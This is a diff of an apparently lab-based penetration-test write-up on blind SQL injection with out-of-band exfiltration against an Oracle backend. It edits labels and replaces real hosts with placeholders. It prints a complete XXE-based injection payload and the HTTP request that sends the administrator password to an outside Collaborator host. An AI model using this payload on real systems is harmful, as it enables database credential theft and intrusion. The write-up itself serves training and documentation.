@@ -297,6 +297,10 @@
 <td style="text-align: left;">Injection / Out-of-Band SQL Injection (OAST)</td>
 </tr>
 <tr>
+<td style="text-align: left;"><strong>CWE</strong></td>
+<td style="text-align: left;">CWE-89 / CWE-611 (Blind SQL Injection with Out-of-Band XXE)</td>
+</tr>
+<tr>
 <td style="text-align: left;"><strong>Difficulty</strong></td>
 <td style="text-align: left;">Practitioner</td>
 </tr>
@@ -314,7 +318,7 @@
 </tr>
 </tbody>
 </table>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218133548.png" /></p>
+<p><img alt="Evidence 1 — Lab 12: Blind SQL Injection with OOB Exfiltration" src="../images/Pasted%20image%2020261218133548.png" /></p>
 <h3 id="attack-chain-summary">Attack Chain Summary</h3>
 <ol>
 <li><strong>Request Interception</strong>: Captured the baseline <code>GET /</code> request in Burp Suite Professional and identified the <code>TrackingId</code> cookie as the injection vector.</li>
@@ -334,28 +338,28 @@
 <hr />
 <h2 id="3-exploitation-walkthrough">3. Exploitation Walkthrough</h2>
 <h3 id="31-capturing-baseline-traffic">3.1 Capturing Baseline Traffic</h3>
-<p>We launched the lab and intercepted the initial <code>GET /</code> request in Burp Suite Professional to inspect the <code>TrackingId</code> cookie.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261221222317.png" /></p>
+<p>We launched the target application and intercepted the initial <code>GET /</code> request in Burp Suite Professional to inspect the <code>TrackingId</code> cookie.</p>
+<p><img alt="Evidence 2 — Lab 12: Blind SQL Injection with OOB Exfiltration" src="../images/Pasted%20image%2020261221222317.png" /></p>
 <h3 id="32-crafting-the-oracle-oast-exfiltration-payload">3.2 Crafting the Oracle OAST Exfiltration Payload</h3>
 <p>Using Oracle's <code>EXTRACTVALUE</code> and <code>xmltype</code> XXE vector, we structured an OOB query template:</p>
 <pre><code class="language-sql">SELECT EXTRACTVALUE(xmltype('&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;&lt;!DOCTYPE root [ &lt;!ENTITY % remote SYSTEM &quot;http://'||(SELECT YOUR-QUERY-HERE)||'.BURP-COLLABORATOR-SUBDOMAIN/&quot;&gt; %remote;]&gt;'),'/l') FROM dual
 </code></pre>
 <p>Replacing the subquery with <code>SELECT password FROM users WHERE username='administrator'</code>, inserting our Burp Collaborator subdomain, and URL-encoding special characters produced the cookie payload:</p>
-<pre><code class="language-text">'+UNION+SELECT+EXTRACTVALUE(xmltype('&lt;%3fxml+version%3d&quot;1.0&quot;+encoding%3d&quot;UTF-8&quot;%3f&gt;&lt;!DOCTYPE+root+[+&lt;!ENTITY+%25+remote+SYSTEM+&quot;http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'.a4fbdlmodc0y5iutofxbw1bcx33urkf9.oastify.com&quot;&gt;+%25remote%3b]&gt;'),'/l')+FROM+dual--
+<pre><code class="language-text">'+UNION+SELECT+EXTRACTVALUE(xmltype('&lt;%3fxml+version%3d&quot;1.0&quot;+encoding%3d&quot;UTF-8&quot;%3f&gt;&lt;!DOCTYPE+root+[+&lt;!ENTITY+%25+remote+SYSTEM+&quot;http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'.&lt;COLLABORATOR_DOMAIN&gt;.oastify.com&quot;&gt;+%25remote%3b]&gt;'),'/l')+FROM+dual--
 </code></pre>
 <p>We injected this payload into <code>TrackingId</code> in Burp Repeater:</p>
 <pre><code class="language-http">GET / HTTP/2
-Host: &lt;lab-instance&gt;.web-security-academy.net
-Cookie: TrackingId=04BdPRDFg7zSTj7G'+UNION+SELECT+EXTRACTVALUE(xmltype('&lt;%3fxml+version%3d&quot;1.0&quot;+encoding%3d&quot;UTF-8&quot;%3f&gt;&lt;!DOCTYPE+root+[+&lt;!ENTITY+%25+remote+SYSTEM+&quot;http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'.a4fbdlmodc0y5iutofxbw1bcx33urkf9.oastify.com&quot;&gt;+%25remote%3b]&gt;'),'/l')+FROM+dual--; session=&lt;SESSION_TOKEN&gt;
+Host: &lt;TARGET_HOST&gt;
+Cookie: TrackingId=&lt;TRACKING_ID&gt;'+UNION+SELECT+EXTRACTVALUE(xmltype('&lt;%3fxml+version%3d&quot;1.0&quot;+encoding%3d&quot;UTF-8&quot;%3f&gt;&lt;!DOCTYPE+root+[+&lt;!ENTITY+%25+remote+SYSTEM+&quot;http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'.&lt;COLLABORATOR_DOMAIN&gt;.oastify.com&quot;&gt;+%25remote%3b]&gt;'),'/l')+FROM+dual--; session=&lt;SESSION_TOKEN&gt;
 </code></pre>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261221222054.png" /></p>
+<p><img alt="Evidence 3 — Lab 12: Blind SQL Injection with OOB Exfiltration" src="../images/Pasted%20image%2020261221222054.png" /></p>
 <h3 id="33-retrieving-the-password-from-burp-collaborator">3.3 Retrieving the Password from Burp Collaborator</h3>
 <p>Polling <strong>Burp Collaborator</strong> revealed an incoming DNS type-A lookup containing the administrator password as the leftmost subdomain label:</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261221222121.png" /></p>
-<pre><code class="language-text">unwiaik9ix7jadyr3kxj.a4fbdlmodc0y5iutofxbw1bcx33urkf9.oastify.com
+<p><img alt="Evidence 4 — Lab 12: Blind SQL Injection with OOB Exfiltration" src="../images/Pasted%20image%2020261221222121.png" /></p>
+<pre><code class="language-text">unwiaik9ix7jadyr3kxj.&lt;COLLABORATOR_DOMAIN&gt;.oastify.com
 </code></pre>
 <p>Authenticating as <code>administrator</code> with the exfiltrated password (<code>unwiaik9ix7jadyr3kxj</code>) confirmed full system compromise.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261221222231.png" /></p>
+<p><img alt="Evidence 5 — Lab 12: Blind SQL Injection with OOB Exfiltration" src="../images/Pasted%20image%2020261221222231.png" /></p>
 <hr />
 <h2 id="4-business-impact-amp-risk-assessment">4. Business Impact &amp; Risk Assessment</h2>
 <ul>
